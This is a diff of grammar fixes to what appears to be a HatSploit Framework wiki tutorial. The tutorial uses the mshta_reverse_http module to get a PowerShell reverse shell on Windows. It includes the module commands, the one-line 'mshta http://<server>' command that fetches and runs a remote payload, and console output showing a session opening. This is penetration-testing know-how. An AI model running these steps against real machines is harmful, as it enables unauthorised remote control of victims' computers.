@@ -1,8 +1,8 @@
-HatSploit Framework one has the ability to exploit Windows through one-line command entered in the command prompt (`cmd.exe`). This is a very simple method to obtain reverse shell with Windows machine, HatSploit starts http server and hosts `*.hta` file on it, after this, all we need from target is to run `mshta http://<server>`. After this, HatSploit will sent target payload we specified in module (learn about payloads here - [[HatSploit Payloads]]).
+HatSploit Framework one has the ability to exploit Windows through one-line command entered in the command prompt (`cmd.exe`). This is a very simple method to obtain reverse shell with Windows machine, HatSploit starts http server and hosts `*.hta` file on it, after this, all we need from a target is to run `mshta http://<server>`. After this, HatSploit will send the payload we specified in the module to the target (learn about payloads here - [[HatSploit Payloads]]).
 
 ## Practising
 
-So, let's use `exploit/windows/stager/mshta_reverse_http` module to start server and host our `*.hta` file. Run `show options` command to see all possible options to fill in.
+So, let's use `exploit/windows/stager/mshta_reverse_http` module to start server and host our `*.hta` file. Run the `show options` command to see all possible options to fill in.
 
 ```
 (hsf)> use exploit/windows/stager/mshta_reverse_http
@@ -31,11 +31,11 @@ Payload Options (windows/generic/powershell_reverse_tcp):
 (hsf: exploit: Windows Mshta Reverse HTTP Stager)>
 ```
 
-Lucky, as you can see, we use `windows/generic/powershell_reverse_tcp` pre-configured by the module payload. This payload will sent Powershell payload, that will establish reverse tcp shell with our HatSploit and we will got the session.
+Lucky, as you can see, we use `windows/generic/powershell_reverse_tcp` pre-configured by the module payload. This payload will be sent by the module to establish a PowerShell reverse tcp shell with our HatSploit, and we'll get the session opened.
 
-Now we should just execute the `run` command to start our http server and wait for connections. For our module config, `mshta` command will looks like this - `mshta http://192.168.2.110:8080`
+Now we should just execute the `run` command to start our http server and wait for connections. For our module config, `mshta` command will look like this - `mshta http://192.168.2.110:8080`
 
-After this command executed, we will got the session.
+After this command executed, we will get the session.
 
 ```
 (hsf: exploit: Windows Mshta Reverse HTTP Stager)> run
@@ -56,7 +56,7 @@ After this command executed, we will got the session.
 [+] Session 0 opened!
 ```
 
-Let's check that this works correct. I'll spawn interactive connection with session we obtained after payload executed.
+Let's check that this works correctly. I'll spawn an interactive connection with the session we obtained after the payload executed.
 
 ```
 (hsf: exploit: Windows Mshta Reverse HTTP Stager)> sessions -l
